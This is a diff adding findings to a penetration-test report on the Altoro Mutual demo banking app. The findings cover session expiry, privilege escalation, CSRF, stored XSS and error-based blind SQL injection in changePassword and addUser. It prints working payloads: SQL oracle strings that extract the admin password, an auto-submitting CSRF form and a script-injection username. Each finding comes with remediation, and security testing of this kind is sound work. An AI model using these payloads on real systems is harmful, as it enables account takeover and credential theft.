@@ -2468,6 +2468,496 @@ This finding is severe in isolation, and **critical when chained with the previo
 
 ---
 
+
+### <li> Finding: Authenticated Session Remains Valid After Account Password Change </li>
+
+**Severity:** Medium
+
+**Affected Endpoint:** `POST /altoromutual/admin/changePassword`
+
+**CWE:** CWE-613 (Insufficient Session Expiration)
+
+**OWASP WSTG Reference:** WSTG-SESS-07 (Testing Session Timeout)
+
+#### Description
+
+The application does not invalidate existing authenticated sessions when an account's password is changed. Sessions established prior to the password change remain valid and active afterward, including sessions other than the one that performed the change.
+
+Changing a password is a primary account-recovery action: when a user suspects their account has been compromised, they change the password to terminate any unauthorized access. If pre-existing sessions survive the password change, an attacker holding a previously issued session token retains full access even after the legitimate user has changed the credentials.
+
+The application also does not require the current (old) password to be submitted in order to set a new one, which further lowers the barrier to abusing a stolen session.
+
+#### Evidence / Proof of Concept
+
+**Step 1 — Establish a session with the original password**
+
+An authenticated session was created by logging in as `admin` with the original password. The issued session token was recorded (referred to below as `<OLD_SESSION_TOKEN>`).
+
+**Step 2 — Change the password from a separate session**
+
+Using a different authenticated session (`JSESSIONID=66B44B9130FEC6CA85667DBD8273957C`), the account password was changed:
+
+```http
+POST /altoromutual/admin/changePassword HTTP/1.1
+Host: 127.0.0.1:8082
+Content-Type: application/x-www-form-urlencoded
+Cookie: JSESSIONID=66B44B9130FEC6CA85667DBD8273957C; AltoroAccounts=...
+
+username=admin&password1=123456&password2=123456&change=Change+Password
+```
+
+**Observed Result:**
+
+```http
+HTTP/1.1 302
+Location: admin.jsp
+Content-Length: 0
+```
+
+The `302` redirect to `admin.jsp` and the application-level successful message ` Requested operation has completed successfully. ` confirm the password change completed successfully.
+
+![alt text](./images/change_password_successfully.png)
+
+**Step 3 — Confirm the pre-existing session is still valid**
+
+After the password change, `<OLD_SESSION_TOKEN>` (issued in Step 1) remained valid and active. The session was able to continue accessing authenticated resources without being forced to re-authenticate with the new password.
+
+> **Note:** To strengthen this finding, re-issue a privileged request (e.g. `POST /altoromutual/admin/addAccount` or `GET /altoromutual/admin/admin.jsp`) using `<OLD_SESSION_TOKEN>` *after* Step 2 and capture the `200 OK` response. This demonstrates the stale session retains privileged capability, not merely that the token is accepted.
+
+#### Impact
+
+An attacker who has obtained a valid session token can retain authenticated access even after the account owner changes the password. This defeats the primary remediation a user would take in response to a suspected compromise.
+
+Potential consequences include:
+
+- Persistence of unauthorized access after credential rotation.
+- Reduced effectiveness of account-recovery and incident-response actions.
+- Combined with the absence of old-password verification on the change operation, an attacker with a stolen session can change the password to lock out the legitimate user while retaining their own access.
+
+#### Remediation
+
+- On a successful password change, invalidate all server-side sessions associated with the account, with the possible exception of the session that initiated the change.
+- Require the current (old) password to be submitted and verified before accepting a new password.
+- Issue a fresh session identifier to the user after the password change, rather than reusing the prior session.
+- Ensure session invalidation is enforced server-side (destroying the session state), not by relying on client-side cookie removal.
+
+---
+
+### <li> Finding: Vertical Privilege Escalation — Low-Privileged User Can Change Administrator Password </li>
+
+**Severity:** High
+
+**Affected Endpoint:** `POST /altoromutual/admin/changePassword`
+
+**CWE:** CWE-269 (Improper Privilege Management), CWE-862 (Missing Authorization)
+
+**OWASP WSTG Reference:** WSTG-ATHZ-03 (Testing for Privilege Escalation)
+
+#### Description
+
+The administrative password-change function does not enforce authorization based on the caller's privilege level, and does not bind the target account to the authenticated session. Any authenticated user — regardless of role — can change the password of an arbitrary account, including the `admin` account, by submitting the target username in the request body.
+
+The application's `AuthFilter` (mapped to `/bank/*` and the admin resources) only verifies that a valid authenticated user exists in the session. It does not verify that the user holds an administrative role, nor that the account named in `username` matches the authenticated user. As a result, the administrative function is exposed to all authenticated users.
+
+This allows full takeover of the administrator account: a low-privileged user can set the admin password to a value of their choosing and then authenticate as `admin`.
+
+#### Evidence / Proof of Concept
+
+**Step 1 — Authenticate as a low-privileged user**
+
+Logged in as `<LOW_PRIV_USER>` (a non-administrative account) and obtained the session token `JSESSIONID=B213D914C6073BAF3C5A5BC65B5BF6FA`.
+
+**Step 2 — Change the admin password using the low-privileged session**
+
+```http
+POST /altoromutual/admin/changePassword HTTP/1.1
+Host: 127.0.0.1:8082
+Content-Type: application/x-www-form-urlencoded
+Referer: http://127.0.0.1:8082/altoromutual/admin/admin.jsp
+Cookie: JSESSIONID=B213D914C6073BAF3C5A5BC65B5BF6FA; AltoroAccounts=
+
+username=admin&password1=1234&password2=1234&change=Change+Password
+```
+
+**Observed Result:**
+
+```http
+HTTP/1.1 302
+Location: admin.jsp
+Content-Length: 0
+```
+
+The `302` redirect to `admin.jsp` indicates the password-change operation was accepted for the `admin` account, despite the request originating from a non-administrative session.
+
+**Step 3 — Confirm account takeover**
+
+Logged out and successfully authenticated as `admin` using the attacker-chosen password (`1234`), confirming full control of the administrator account.
+
+> **Verification note:** This finding requires two supporting artifacts to be conclusive: (1) evidence that session `B213D914...` was authenticated as a non-administrative user (e.g. the login response for `<LOW_PRIV_USER>`), and (2) the successful `admin` login with the new password from Step 3. Without both, the request alone does not distinguish a privilege-escalation from an administrator changing their own password.
+
+#### Impact
+
+Any registered, low-privileged user can take full control of the administrator account without any additional prerequisites (no stolen session, no social engineering). This grants access to all administrative functionality and represents a complete compromise of the application's access-control model.
+
+Potential consequences include:
+
+- Full takeover of the administrator account by any authenticated user.
+- Unauthorized access to all administrative functions.
+- Lockout of the legitimate administrator (the attacker controls the new password).
+- A foundation for further compromise using elevated privileges.
+
+#### Remediation
+
+- Enforce role-based authorization server-side on all administrative endpoints; verify the caller holds an administrative role before processing the request.
+- Bind the target account to the authenticated session: a non-administrative user must only be able to change their own password, and the `username` parameter should not be trusted to designate an arbitrary target.
+- Require the current (old) password to be submitted and verified before accepting a new password.
+- Apply authorization checks within the handler/servlet itself, not solely in a servlet filter that checks authentication only.
+
+---
+
+### <li> Finding: SQL Injection in Password-Change Function (Error-Based Blind) </li>
+
+**Severity:** Critical
+
+**Affected Endpoint:** `POST /altoromutual/admin/changePassword` (parameters: `username`, `password1`)
+
+**CWE:** CWE-89 (Improper Neutralization of Special Elements used in an SQL Command)
+
+**OWASP WSTG Reference:** WSTG-INPV-05 (Testing for SQL Injection)
+
+#### Description
+
+The password-change function builds its SQL statement by directly concatenating user-supplied input, with no parameterization or sanitization. Both the `username` and `password1` request parameters are injectable. An authenticated user can break out of the intended string context and inject arbitrary SQL into the `UPDATE` statement.
+
+Because the handler returns the raw exception text to the caller, and because an `UPDATE` affecting zero rows is not an error (so the normal response does not differ between a matching and non-matching `WHERE`), standard content-based boolean and UNION techniques do not apply. Data extraction is instead achieved via an **error-based oracle**: a `CASE` expression that executes cleanly when a tested condition is true and raises a division-by-zero error when it is false. The reflected "success" versus "divide by zero" responses form a reliable one-bit oracle, allowing full blind extraction of database contents character by character.
+
+#### Evidence / Proof of Concept
+
+**Root Cause (white-box)**
+
+```java
+public static String changePassword(String username, String password) {
+    try {
+        Connection connection = getConnection();
+        Statement statement = connection.createStatement();
+        statement.execute(
+            "UPDATE PEOPLE SET PASSWORD = '" + password +
+            "' WHERE USER_ID = '" + username + "'");
+        return null;
+    } catch (SQLException e) {
+        return e.toString();   // raw error reflected to the user
+    }
+}
+```
+
+**Step 1 — Confirm injection (error reflected)**
+
+An unbalanced quote in `username` breaks SQL parsing and the raw error is returned to the page:
+
+```
+username=admin'  ...
+-> Error: java.sql.SQLSyntaxErrorException: Lexical error ... Encountered: <EOF> ...
+```
+
+**Step 2 — Establish an error-based oracle**
+
+A `CASE` expression is injected so that a true condition completes normally and a false condition triggers a runtime error:
+
+```sql
+... WHERE USER_ID='admin'
+    AND (CASE WHEN (<condition>) THEN 1 ELSE 1/0 END)=1
+    AND '1'='1'
+```
+
+- `<condition>` true  -> `Requested operation has completed successfully.`
+- `<condition>` false -> `Error: ... divide by zero`
+
+**Step 3 — Extract data character by character**
+
+The oracle is combined with `SUBSTR` and `LENGTH` to read arbitrary values. Confirmed working request (tests the 2nd character of a stored password):
+
+```http
+POST /altoromutual/admin/changePassword HTTP/1.1
+Host: 127.0.0.1:8082
+Content-Type: application/x-www-form-urlencoded
+Cookie: JSESSIONID=<VALID_SESSION_TOKEN>
+
+username=admin' AND (CASE WHEN SUBSTR((SELECT PASSWORD FROM PEOPLE WHERE USER_ID='admin'),2,1)='a' THEN 1 ELSE 1/0 END)=1 AND '1'='1&password1=bronx&password2=bronx&change=Change+Password
+```
+
+Iterating the `SUBSTR` position and binary-searching each character (and enumerating rows via `OFFSET n ROWS FETCH NEXT 1 ROWS ONLY`) allows extraction of any value in the database, including all `USER_ID` and `PASSWORD` rows in the `PEOPLE` table and the Derby system catalogs (`SYS.SYSTABLES`, `SYS.SYSCOLUMNS`).
+
+#### Impact
+
+An authenticated user can read and modify arbitrary data in the application database:
+
+- **Confidentiality:** full extraction of all stored credentials and any other data, via the error-based oracle.
+- **Integrity:** the injection resides in an `UPDATE` statement, so a crafted `WHERE` (e.g. an always-true condition) can overwrite data across the table, including resetting every user's password.
+- Combined with the reflected error messages, exploitation requires no blind guesswork about the backend.
+
+#### Remediation
+
+- Use parameterized queries (`PreparedStatement` with bind variables) for all SQL; never concatenate user input into statements.
+- Apply server-side input validation (type, length, allowed characters) as defense in depth.
+- Return generic error messages to the client; log detailed exceptions server-side only (this also resolves the related verbose-error finding).
+- Enforce least-privilege on the application's database account.
+
+---
+
+### <li> Finding: Cross-Site Request Forgery on Password-Change Function </li>
+
+**Severity:** High
+
+**Affected Endpoint:** `POST /altoromutual/admin/changePassword`
+
+**CWE:** CWE-352 (Cross-Site Request Forgery)
+
+**OWASP WSTG Reference:** WSTG-SESS-05 (Testing for Cross Site Request Forgery)
+
+#### Description
+
+The password-change function performs a state-changing operation while relying solely on the ambient session cookie for authorization. The request carries no anti-CSRF token, the server does not validate the `Origin`/`Referer` header, no custom header is required, and the current password is not required. A cross-origin page can therefore force an authenticated victim's browser to change a password without the victim's knowledge.
+
+Because the target account is specified by the client-supplied `username` parameter (which is not bound to the session and not authorization-checked), the attack can target the administrator account directly, resulting in account takeover.
+
+#### Evidence / Proof of Concept
+
+**1. No anti-CSRF token**
+
+The request body contains no token; authorization depends only on the session cookie:
+
+```
+username=admin&password1=bronx&password2=bronx&change=Change+Password
+```
+
+**2. Origin/Referer not validated**
+
+Replaying the request with a forged, attacker-controlled `Referer` still succeeded:
+
+```
+Referer: http://example.com
+-> HTTP/1.1 302  Location: admin.jsp   (password changed)
+```
+
+**3. Cross-origin exploitation confirmed**
+
+The following PoC was loaded from a different origin (a local `file://` HTML document) in a browser with an authenticated Altoro session. The form auto-submitted and the admin password was changed to the attacker-chosen value, confirming the session cookie is attached on cross-site requests (SameSite does not prevent the attack):
+
+```html
+<html>
+  <body>
+    <form action="http://127.0.0.1:8082/altoromutual/admin/changePassword" method="POST">
+      <input type="hidden" name="username" value="admin" />
+      <input type="hidden" name="password1" value="bronx1" />
+      <input type="hidden" name="password2" value="bronx1" />
+      <input type="hidden" name="change" value="Change Password" />
+    </form>
+    <script>document.forms[0].submit();</script>
+  </body>
+</html>
+```
+
+Logging in afterwards as `admin` with the attacker-set password confirmed the change.
+
+#### Impact
+
+An attacker can take over an arbitrary account, including the administrator, by luring an authenticated victim to a malicious page. No interaction beyond visiting the page is required. Because `username` is attacker-controlled and the current password is not verified, the admin account can be targeted directly, and the legitimate owner is locked out.
+
+#### Remediation
+
+- Implement a per-session, unpredictable anti-CSRF token on all state-changing requests and validate it server-side.
+- Validate the `Origin`/`Referer` header as defense in depth.
+- Require the user's current password to authorize a password change.
+- Set session cookies with `SameSite=Strict` (or `Lax`) and `Secure`.
+- Bind the operation to the authenticated session rather than a client-supplied `username`.
+
+---
+
+### <li> Finding: Password Change Does Not Require the Current Password </li>
+
+**Severity:** Medium
+
+**Affected Endpoint:** `POST /altoromutual/admin/changePassword`
+
+**CWE:** CWE-620 (Unverified Password Change)
+
+**OWASP WSTG Reference:** WSTG-ATHN-09 (Testing for Weak Password Change or Reset Functionalities)
+
+#### Description
+
+The password-change function sets a new password using only `username`, `password1`, and `password2`. It does not require or verify the account's current password. This removes a key safeguard and acts as a force-multiplier for other issues on the same endpoint: combined with the absence of a CSRF token (CWE-352) and the lack of authorization on the `username` parameter (CWE-862), an attacker can change an arbitrary account's password without ever knowing the existing one.
+
+#### Evidence / Proof of Concept
+
+A successful change requires no current-password field:
+
+```
+username=admin&password1=bronx&password2=bronx&change=Change+Password
+-> HTTP/1.1 302  Location: admin.jsp   (password changed)
+```
+
+No `oldPassword`/`currentPassword` parameter is present or validated.
+
+#### Impact
+
+Any actor able to issue the request — via CSRF, a hijacked session, or the broken authorization on `username` — can take over an account without possessing its current credentials. See also the CSRF (CWE-352) and missing-authorization (CWE-862) findings on this endpoint.
+
+#### Remediation
+
+- Require the user's current password and verify it server-side before applying any change.
+- Re-authenticate for sensitive actions and combine with an anti-CSRF token.
+
+---
+
+### <li> Finding: Weak Password Policy </li>
+
+**Severity:** Low
+
+**Affected Endpoint:** `POST /altoromutual/admin/changePassword`
+
+**CWE:** CWE-521 (Weak Password Requirements)
+
+**OWASP WSTG Reference:** WSTG-ATHN-07 (Testing for Weak Password Policy)
+
+#### Description
+
+The application accepts trivially weak passwords. Values such as `1234` and `bronx` were accepted with no minimum length, complexity, or common-password checks enforced.
+
+#### Evidence / Proof of Concept
+
+```
+username=admin&password1=1234&password2=1234&change=Change+Password
+-> HTTP/1.1 302  Location: admin.jsp   (accepted)
+```
+
+Short, all-lowercase, and dictionary values are accepted without rejection.
+
+#### Impact
+
+Weak passwords are easily guessed or brute-forced, increasing the risk of account compromise, especially given the absence of account lockout.
+
+#### Remediation
+
+- Enforce a minimum length (e.g. 12+ characters) and complexity, and screen against breached/common-password lists.
+- Add account lockout / rate limiting on authentication.
+
+---
+
+### <li> Finding: Stored Cross-Site Scripting in User Management (addUser) </li>
+
+**Severity:** High
+
+**Affected Endpoint:** `POST /altoromutual/admin/addUser` (parameter: `username`); rendered on `/altoromutual/admin/admin.jsp`
+
+**CWE:** CWE-79 (Improper Neutralization of Input During Web Page Generation)
+
+**OWASP WSTG Reference:** WSTG-INPV-02 (Testing for Stored Cross Site Scripting)
+
+#### Description
+
+The user-creation function stores the `username` value without sanitization and the administrative page (`admin.jsp`) later renders it into the HTML of a user dropdown without output encoding. A script supplied as a username is persisted to the database and executes in the browser of any user who subsequently loads `admin.jsp` — including administrators.
+
+Because the administrative endpoints enforce authentication but not authorization (see the related missing-authorization finding), any authenticated low-privileged user can reach `addUser` and plant a stored payload that runs in an administrator's session, forming a privilege-escalation chain.
+
+#### Evidence / Proof of Concept
+
+**Step 1 — Store the payload via `addUser`**
+
+```http
+POST /altoromutual/admin/addUser HTTP/1.1
+Host: 127.0.0.1:8082
+Content-Type: application/x-www-form-urlencoded
+Cookie: JSESSIONID=<VALID_SESSION_TOKEN>
+
+firstname=Thomas&lastname=Cruise&username=tompibdq<script>alert("shan")</script>koy9f&password1=33baobao&password2=33baobao&add=Add+User
+```
+
+Response: `HTTP/1.1 302  Location: admin.jsp`.
+
+**Step 2 — Payload reflected unencoded from storage**
+
+A subsequent, payload-free request `GET /altoromutual/admin/admin.jsp` returns the stored value rendered without encoding inside a `<select>` option:
+
+```html
+<option value="tompibdq<script>alert("shan")</script>koy9f">...
+```
+
+**Step 3 — Execution confirmed**
+
+Loading `admin.jsp` (clean URL, no payload in the request) executed the injected script: the `alert("shan")` dialog fired in the browser. Because the triggering request contains no payload, the script originates from storage — confirming this is stored (persistent) XSS, not reflected.
+
+#### Impact
+
+Arbitrary JavaScript executes in the context of any user viewing the admin user list, in the victim's authenticated session. An attacker can steal session cookies (if not `HttpOnly`), perform actions as the victim, or pivot further. Combined with the lack of role-based authorization on the admin endpoints, a low-privileged user can plant a payload that executes in an administrator's browser, achieving privilege escalation.
+
+#### Remediation
+
+- Apply context-appropriate output encoding when rendering user-supplied data into HTML (HTML-entity-encode `< > " ' &`); prefer a framework auto-escaping mechanism / JSTL `<c:out>`.
+- Validate and constrain input (e.g. an allow-list character set for usernames) as defense in depth.
+- Set `HttpOnly` (and `Secure`, `SameSite`) on session cookies to limit cookie theft via XSS.
+- Deploy a Content-Security-Policy to reduce the impact of injected scripts.
+- Enforce role-based authorization on all administrative endpoints so low-privileged users cannot reach `addUser`.
+
+---
+
+### <li> Finding: SQL Injection in User Creation (addUser, Error-Based Blind) </li>
+
+**Severity:** Critical
+
+**Affected Endpoint:** `POST /altoromutual/admin/addUser` (parameter: `username`)
+
+**CWE:** CWE-89 (Improper Neutralization of Special Elements used in an SQL Command)
+
+**OWASP WSTG Reference:** WSTG-INPV-05 (Testing for SQL Injection)
+
+#### Description
+
+The user-creation function builds its `INSERT` statement by directly concatenating the `username` parameter into the SQL string, with no parameterization or sanitization. An authenticated user can break out of the intended string context and inject arbitrary SQL into the statement.
+
+The backend is Apache Derby, which does not support stacked queries and has no sleep function, and the injection sits in an `INSERT` statement where UNION and standard content-based boolean techniques do not apply. However, the handler returns raw exception text to the page, enabling **error-based blind** extraction: a `CASE` expression is crafted so that a tested condition executes cleanly when true and raises a division-by-zero error when false. The resulting "success" versus "error" responses form a reliable oracle for extracting arbitrary database contents character by character. (This is the same concatenation weakness also present in `changePassword`; see that finding.)
+
+#### Evidence / Proof of Concept
+
+**Establish the oracle (true -> success, false -> divide by zero)**
+
+The division is wrapped in a string function (`SUBSTR`) so the `ELSE` branch is VARCHAR-typed and satisfies Derby's string-concatenation context, while still raising a runtime error when evaluated:
+
+```
+username=thomp1'||(CASE WHEN (1=2) THEN '' ELSE SUBSTR('x',1/0,1) END)||'
+  -> Error: java.sql.SQLDataException: Attempt to divide by zero.
+
+username=thomp1'||(CASE WHEN (1=1) THEN '' ELSE SUBSTR('x',1/0,1) END)||'
+  -> Requested operation has completed successfully.
+```
+
+**Extract data (admin password recovered)**
+
+```
+firstname=Shan&lastname=Shan&username=thomp1'||(CASE WHEN SUBSTR((SELECT PASSWORD FROM PEOPLE WHERE USER_ID='admin'),2,1)='d' THEN '' ELSE SUBSTR('x',1/0,1) END)||'&password1=33baobao&password2=33baobao&add=Add+User
+  -> Requested operation has completed successfully.   (2nd char of admin's password = 'd')
+```
+
+Iterating the `SUBSTR` position and binary-searching each character recovers the full stored password of any account; the Derby system catalogs (`SYS.SYSTABLES`, `SYS.SYSCOLUMNS`) allow full schema enumeration.
+
+**Note on exploitation mechanics:** because `USER_ID` is a primary key, each successful (true) probe inserts a row named after the prefix, so a fixed prefix causes a primary-key collision on the next true result. A unique prefix per request (e.g. via a Burp Intruder Pitchfork counter) avoids this.
+
+#### Impact
+
+An authenticated user can read and modify arbitrary data in the application database:
+
+- **Confidentiality:** full extraction of all stored data, including every account's plaintext credentials.
+- **Integrity:** the injection resides in an `INSERT` statement, allowing manipulation of inserted data; the injectable `username` may also permit control over other inserted column values (e.g. the account `ROLE`), warranting review for privilege-escalation potential.
+- Reflected database errors make exploitation reliable. Because `addUser` is reachable by any authenticated user (see the missing-authorization finding), the barrier to exploitation is minimal.
+
+#### Remediation
+
+- Use parameterized queries (`PreparedStatement` with bind variables) for all database access; never concatenate user input into SQL.
+- Apply server-side input validation (type, length, allowed characters) as defense in depth.
+- Return generic error messages to the client and log detailed exceptions server-side only.
+- Enforce least privilege on the application's database account.
+
+---
+
 </ol>
 
 ## 9. Remediation Roadmap
